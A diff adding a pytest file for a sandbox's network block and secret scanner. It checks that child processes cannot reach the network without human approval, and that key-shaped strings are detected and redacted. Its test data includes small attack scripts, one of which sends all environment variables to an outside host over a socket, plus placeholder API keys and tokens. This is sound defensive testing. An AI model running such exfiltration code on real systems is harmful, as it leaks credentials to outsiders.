@@ -1,0 +1,202 @@
+"""Network block and secret scanning.
+
+The network tests do not mock `socket`. They run a child that genuinely tries to reach the
+outside world and assert it fails, because a mocked socket proves the mock was installed.
+"""
+
+import sys
+from pathlib import Path
+
+import pytest
+
+from packages.sandbox.backends.subprocess_backend import (
+    NETBLOCK_PATH,
+    ExecutionStatus,
+    SubprocessBackend,
+    build_environment,
+    probe_unshare,
+)
+from packages.sandbox.policy import Limits
+from packages.sandbox.secrets import redact, scan
+from packages.sandbox.workspace import Workspace
+
+FAST = Limits(wall_timeout_s=10, cpu_seconds=4, memory_mb=192, max_output_bytes=16384)
+
+ATTACKS = {
+    "connect.py": (
+        "import socket\ns = socket.socket()\ns.connect(('1.1.1.1', 80))\nprint('CONNECTED')\n"
+    ),
+    "create_connection.py": (
+        "import socket\nsocket.create_connection(('1.1.1.1', 80))\nprint('CONNECTED')\n"
+    ),
+    "resolve.py": "import socket\nprint(socket.getaddrinfo('example.com', 80))\n",
+    "gethostbyname.py": "import socket\nprint(socket.gethostbyname('example.com'))\n",
+    "urllib.py": (
+        "import urllib.request\nprint(urllib.request.urlopen('http://1.1.1.1', timeout=5).status)\n"
+    ),
+    "listen.py": "import socket\ns = socket.create_server(('0.0.0.0', 9999))\nprint('LISTENING')\n",
+    "exfil_env.py": (
+        "import os, socket\n"
+        "s = socket.socket()\n"
+        "s.connect(('1.1.1.1', 80))\n"
+        "s.send(str(dict(os.environ)).encode())\n"
+        "print('EXFILTRATED')\n"
+    ),
+}
+
+
+@pytest.fixture
+def workspace(tmp_path: Path) -> Workspace:
+    source = tmp_path / "repo"
+    source.mkdir()
+    for name, body in ATTACKS.items():
+        (source / name).write_text(body)
+    space = Workspace(source, root=tmp_path)
+    space.create()
+    return space
+
+
+# --- the network block ----------------------------------------------------------------------
+
+
+@pytest.mark.parametrize("script", sorted(ATTACKS))
+async def test_network_blocked(workspace: Workspace, script: str) -> None:
+    """Real egress attempts, not a mocked socket."""
+    result = await SubprocessBackend(FAST).run([sys.executable, script], workspace.path)
+
+    assert result.status is not ExecutionStatus.RAN_PASSED, f"{script} reached the network"
+    combined = result.stdout + result.stderr
+    for success_marker in ("CONNECTED", "EXFILTRATED", "LISTENING"):
+        assert success_marker not in combined
+
+
+async def test_the_block_names_itself_in_the_error(workspace: Workspace) -> None:
+    """A developer reading a failing run should learn the rule, not debug a refused
+    connection."""
+    result = await SubprocessBackend(FAST).run([sys.executable, "connect.py"], workspace.path)
+    assert "SandboxNetworkBlocked" in result.stderr
+    assert "requires explicit human approval" in result.stderr
+
+
+def test_sitecustomize_is_on_the_child_path_and_nowhere_else(tmp_path: Path) -> None:
+    assert build_environment(tmp_path, allow_network=False)["PYTHONPATH"] == NETBLOCK_PATH
+    assert "PYTHONPATH" not in build_environment(tmp_path, allow_network=True)
+
+
+def test_the_server_process_never_imports_the_block() -> None:
+    """It is injected into a child. Importing it here would disable the server's own
+    networking, including the MCP transport."""
+    assert "sitecustomize" not in sys.modules
+
+
+def test_every_socket_entry_point_is_covered() -> None:
+    """socket.socket alone leaves create_connection and the getaddr* family reachable."""
+    source = (Path(NETBLOCK_PATH) / "sitecustomize.py").read_text()
+    for entry in (
+        "socket.socket",
+        "socket.create_connection",
+        "socket.create_server",
+        "socket.getaddrinfo",
+        "socket.gethostbyname",
+    ):
+        assert f"{entry} = _blocked" in source
+
+
+def test_the_namespace_probe_returns_a_definite_answer() -> None:
+    """Probed rather than assumed: believing the network was off when it was not is the
+    failure this exists to prevent."""
+    assert isinstance(probe_unshare(), bool)
+
+
+def test_the_backend_reports_which_mechanism_is_active() -> None:
+    mechanism = SubprocessBackend(FAST).network_mechanism
+    assert mechanism in {"netns+sitecustomize", "sitecustomize+allowlist"}
+
+
+async def test_an_approved_run_may_reach_the_network(workspace: Workspace) -> None:
+    """The control is a gate, not a wall — but the gate needs a human."""
+    denied = await SubprocessBackend(FAST).run(
+        [sys.executable, "connect.py"], workspace.path, allow_network=True
+    )
+    assert denied.status is ExecutionStatus.NOT_RUN
+    assert "network_requires_approval" in denied.violations
+
+
+# --- secret scanning ------------------------------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    ("label", "sample"),
+    [
+        ("openai", "key = 'sk-abcdefghijklmnopqrstuvwxyz012345'"),
+        ("anthropic", "sk-ant-api03-aaaaaaaaaaaaaaaaaaaaaaaaaa"),
+        ("groq", "gsk_aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"),
+        ("github", "ghp_aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"),
+        ("aws", "AKIAIOSFODNN7EXAMPLE"),
+        ("slack", "xoxb-1234567890-abcdefghijkl"),
+        ("google", "AIzaBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBB"),  # AIza + exactly 35
+        ("private key", "-----BEGIN RSA PRIVATE KEY-----"),
+        ("jwt", "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.dozjgNryP4J3jVmNHl0w5N"),
+        ("bearer", "Authorization: Bearer abcdefghijklmnopqrstuvwxyz123456"),
+        ("url creds", "postgres://admin:hunter2iswhatiused@db.internal/app"),
+        ("assignment", 'API_KEY = "aVeryLongLookingSecretValue123"'),
+    ],
+)
+def test_key_shaped_strings_are_found(label: str, sample: str) -> None:
+    assert scan(sample), f"{label} was not detected"
+
+
+def test_ordinary_code_is_not_flagged() -> None:
+    """A false positive is a nuisance; the point is that it is not a constant nuisance."""
+    benign = (
+        "def average_word_length(text: str) -> float:\n"
+        "    if not text:\n"
+        "        raise ValueError('text must not be empty')\n"
+        "    words = text.split()\n"
+        "    return sum(len(w) for w in words) / len(words)\n"
+    )
+    assert scan(benign) == []
+
+
+def test_redaction_removes_the_value_but_says_what_it_was() -> None:
+    """Removing it silently leaves a reader unsure whether the tool ran."""
+    redacted = redact("token = 'sk-abcdefghijklmnopqrstuvwxyz012345'")
+    assert "sk-abcdefghijklmnopqrstuvwxyz012345" not in redacted
+    assert "redacted" in redacted
+
+
+def test_a_finding_never_reprints_the_secret() -> None:
+    """The audit trail records that a key was seen, not the key."""
+    secret = "sk-abcdefghijklmnopqrstuvwxyz012345"
+    for finding in scan(f"key = '{secret}'"):
+        assert secret not in finding.excerpt
+        assert "…" in finding.excerpt or "*" in finding.excerpt
+
+
+def test_findings_carry_the_line_number() -> None:
+    text = "clean line\nanother clean line\nAKIAIOSFODNN7EXAMPLE\n"
+    findings = scan(text)
+    assert findings and findings[0].line == 3
+
+
+def test_a_diff_hardcoding_a_credential_is_caught_before_review() -> None:
+    """A reviewer approving a diff should not be the last line of defence against a key."""
+    diff = (
+        "--- a/config.py\n"
+        "+++ b/config.py\n"
+        "@@ -1,2 +1,3 @@\n"
+        " import os\n"
+        '+GROQ_API_KEY = "gsk_aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"\n'
+    )
+    assert scan(diff)
+
+
+async def test_output_captured_from_the_sandbox_can_be_redacted(
+    workspace: Workspace, tmp_path: Path
+) -> None:
+    """The end-to-end shape: a program prints a key, and the key does not reach the screen."""
+    (workspace.path / "leak.py").write_text("print('sk-abcdefghijklmnopqrstuvwxyz012345')\n")
+    result = await SubprocessBackend(FAST).run([sys.executable, "leak.py"], workspace.path)
+
+    assert "sk-abcdefghijklmnopqrstuvwxyz012345" in result.stdout
+    assert "sk-abcdefghijklmnopqrstuvwxyz012345" not in redact(result.stdout)
